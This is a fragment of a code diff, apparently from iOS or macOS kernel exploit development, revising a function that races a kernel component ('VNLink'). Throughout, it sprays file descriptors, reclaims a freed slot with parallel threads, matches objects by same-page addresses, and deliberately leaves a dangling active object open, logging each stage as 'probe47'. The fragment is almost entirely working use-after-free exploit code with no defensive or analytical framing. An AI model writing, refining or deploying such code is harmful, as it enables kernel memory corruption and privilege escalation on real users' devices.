+                if (e >= 30.0) break;
+                usleep(20000);
+            }
+            int s_after = p26_region_mapped(su_det);
+            if (co_dt >= 0 || !s_after) {
+                if (co_dt < 0) co_dt = vnl_now() - t_arm;
+                usleep(200000);
+            }
+            [[ProbeLog shared] log:@"probe47: B%d PROMO_CALLOUT dt=%.3f mapped=%d t=%.3f", attempt, co_dt, s_after, vnl_now() - ta];
+            if (s_after) {
+                int h2ok = 0, h2fail = 0;
+                for (int i = 0; i < P26_SPRAY_CAP; i++) {
+                    if (g_p30_fds[i] < 0) continue;
+                    for (int k = 0; k < 2; k++) {
+                        uint8_t b[60];
+                        errno = 0;
+                        if (p26_add_flow(g_p30_fds[i], g_p30_cids[i], b) == 0) h2ok++; else h2fail++;
+                    }
+                }
+                if (sfd >= 0) close(sfd);
+                if (pfd >= 0) close(pfd);
+                [[ProbeLog shared] log:@"probe47: B%d PROMO_TIMEOUT_HARDEN added2x512=%d fail=%d; burst fds left open; abort run", attempt, h2ok, h2fail];
                 return;
             }
+
+            // 8) fast 1024-candidate reclaim immediately after callout (Y slot just freed)
+            int reclaim_n = P31_RECLAIM_MAX;
+            int avail = fd_budget - P26_SPRAY_CAP - 160;
+            if (reclaim_n > avail) reclaim_n = avail;
+            if (reclaim_n < 16) { [[ProbeLog shared] log:@"probe47: B%d reclaim budget low avail=%d", attempt, avail]; return; }
             g_p31_reclaim_count = reclaim_n;
-            for (int i = 0; i < P31_RECLAIM_MAX; i++) {
-                g_p31_rc_fds[i] = -1;
-                g_p31_rc_ready[i] = 0;
-                g_p31_rc_su[i] = 0;
-            }
+            for (int i = 0; i < P31_RECLAIM_MAX; i++) { g_p31_rc_fds[i] = -1; g_p31_rc_ready[i] = 0; g_p31_rc_su[i] = 0; }
             struct p31_rarg rargs[P26_SPRAY_THREADS];
             pthread_t rth[P26_SPRAY_THREADS];
             int rstarted = 0;
             int rper = (reclaim_n + P26_SPRAY_THREADS - 1) / P26_SPRAY_THREADS;
-            double reclaim_start = t_arm + 9.70;
+            double rstart = vnl_now();
             for (int i = 0; i < P26_SPRAY_THREADS; i++) {
-                rargs[i].tid = i;
-                rargs[i].per = rper;
-                rargs[i].pace_us = 14000;
-                rargs[i].start_at = reclaim_start;
+                rargs[i].tid = i; rargs[i].per = rper; rargs[i].pace_us = 0; rargs[i].start_at = rstart;
                 if (pthread_create(&rth[i], NULL, p31_reclaim_worker, &rargs[i]) == 0) rstarted++;
             }
             for (int i = 0; i < rstarted; i++) pthread_join(rth[i], NULL);
-            double t_join = vnl_now();
-            double wake = t_arm + 12.0;
-            if (vnl_now() < wake) usleep((useconds_t)((wake - vnl_now()) * 1e6));
             int rc_ready = 0;
-            for (int i = 0; i < reclaim_n; i++) { if (g_p31_rc_ready[i]) rc_ready++; }
-            [[ProbeLog shared] log:@"probe46: B%d PROMO2 callout_wait_done rc_ready=%d/%d rthreads=%d join_t=%.3f t=%.3f",
-                attempt, rc_ready, reclaim_n, rstarted, t_join - t_arm, vnl_now() - ta];
-            if (rc_ready < 16) {
-                [[ProbeLog shared] log:@"probe46: B%d reclaim too few -> abort", attempt];
-                return;
-            }
+            for (int i = 0; i < reclaim_n; i++) if (g_p31_rc_ready[i]) rc_ready++;
+            [[ProbeLog shared] log:@"probe47: B%d PROMO_RECLAIM ready=%d/%d rthreads=%d dt_ms=%.2f t=%.3f",
+                attempt, rc_ready, reclaim_n, rstarted, (vnl_now() - rstart) * 1000.0, vnl_now() - ta];
+            if (rc_ready < 16) { [[ProbeLog shared] log:@"probe47: B%d reclaim too few -> abort", attempt]; return; }
 
-            // 12) identify Y/Z by ADD_FLOW uaddr same-page match with candidate su
+            // 9) ADD_FLOW on every burst fd; normal (active NULL) creates new arena; Y binds to candidate
+            //    occupying its freed slot and returns uaddr on the candidate's mapped stats page.
             int found = -1, zidx = -1, scanned = 0, addfail = 0;
             uint64_t fu = 0, fsu = 0;
             uint8_t yreg[16];
@@ -1921,39 +1369,33 @@ void ProbeVNLinkRace(void) {
                     if ((u >> 12) == (su >> 12)) {
                         found = i; zidx = j; fu = u; fsu = su;
                         memcpy(yreg, b + 16, 16);
-                        [[ProbeLog shared] log:@"probe46: B%d MATCH Y=%d Z=%d uaddr=%llu suZ=%llu diff=%lld samepage=1 scanned=%d t=%.3f",
+                        [[ProbeLog shared] log:@"probe47: B%d MATCH Y=%d Z=%d uaddr=%llu suZ=%llu diff=%lld samepage=1 scanned=%d t=%.3f",
                             attempt, found, zidx, fu, fsu, diff, scanned, vnl_now() - ta];
                         break;
                     }
                 }
             }
-            [[ProbeLog shared] log:@"probe46: B%d IDENT done scanned=%d addfail=%d found=%d mindiff=%lld minj=%d dt_ms=%.2f",
+            [[ProbeLog shared] log:@"probe47: B%d IDENT done scanned=%d addfail=%d found=%d mindiff=%lld minj=%d dt_ms=%.2f",
                 attempt, scanned, addfail, found, mindiff, minj, (vnl_now() - t_id0) * 1000.0];
-
             if (found >= 0) {
                 int yfd = g_p30_fds[found];
                 int zfd = g_p31_rc_fds[zidx];
                 double t6 = vnl_now();
-                if (zfd >= 0) {
-                    close(zfd);
-                    g_p31_rc_fds[zidx] = -1;
-                }
-                [[ProbeLog shared] log:@"probe46: B%d ORPHAN closed owner fdZ=%d (candidate %d) t=%.3f",
+                if (zfd >= 0) { close(zfd); g_p31_rc_fds[zidx] = -1; }
+                [[ProbeLog shared] log:@"probe47: B%d ORPHAN closed owner fdZ=%d (candidate %d) t=%.3f",
                     attempt, zfd, zidx, vnl_now() - ta];
                 errno = 0;
                 long rf = p26_remove_flow(yfd, yreg);
                 int rfe = errno;
                 double t7 = vnl_now();
-                [[ProbeLog shared] log:@"probe46: B%d DANGLING_ACTIVE_READY fdY=%d Y=%d Z=%d remove_flowY r=%ld e=%d uaddr=%llu suZ=%llu remove_ms=%.2f t=%.3f (fdY left open)",
+                [[ProbeLog shared] log:@"probe47: B%d DANGLING_ACTIVE_READY fdY=%d Y=%d Z=%d remove_flowY r=%ld e=%d uaddr=%llu suZ=%llu remove_ms=%.2f t=%.3f (fdY left open)",
                     attempt, yfd, found, zidx, rf, rfe, fu, fsu, (t7 - t6) * 1000.0, vnl_now() - ta];
-                if (rf != 0) {
-                    [[ProbeLog shared] log:@"probe46: B%d remove_flowY failed; dangling state NOT established cleanly", attempt];
-                }
                 return;
             }
 
-            // no match: cleanup current attempt (S, candidates, burst fds); abandoned fdAs stay open
+            // cleanup no-match attempt (S/P/candidates/burst fds; fdA already closed cleanly/leaked)
             if (sfd >= 0) close(sfd);
+            if (pfd >= 0) close(pfd);
             int rc_closed = 0;
             for (int i = 0; i < reclaim_n; i++) {
                 if (g_p31_rc_fds[i] >= 0) { close(g_p31_rc_fds[i]); g_p31_rc_fds[i] = -1; rc_closed++; }
@@ -1962,11 +1404,11 @@ void ProbeVNLinkRace(void) {
             for (int i = 0; i < P26_SPRAY_CAP; i++) {
                 if (g_p30_fds[i] >= 0) { close(g_p30_fds[i]); g_p30_fds[i] = -1; b_closed++; }
             }
-            [[ProbeLog shared] log:@"probe46: B%d NO_MATCH cleanup closed sentinel=1 rc=%d burst=%d -> next attempt t=%.3f",
+            [[ProbeLog shared] log:@"probe47: B%d NO_MATCH cleanup closed S=1 P=1 rc=%d burst=%d -> next attempt t=%.3f",
                 attempt, rc_closed, b_closed, vnl_now() - ta];
             usleep(150000);
         }
     }
 
-    [[ProbeLog shared] log:@"probe46: all attempts completed without match"];
+    [[ProbeLog shared] log:@"probe47: all attempts completed without match"];
 }
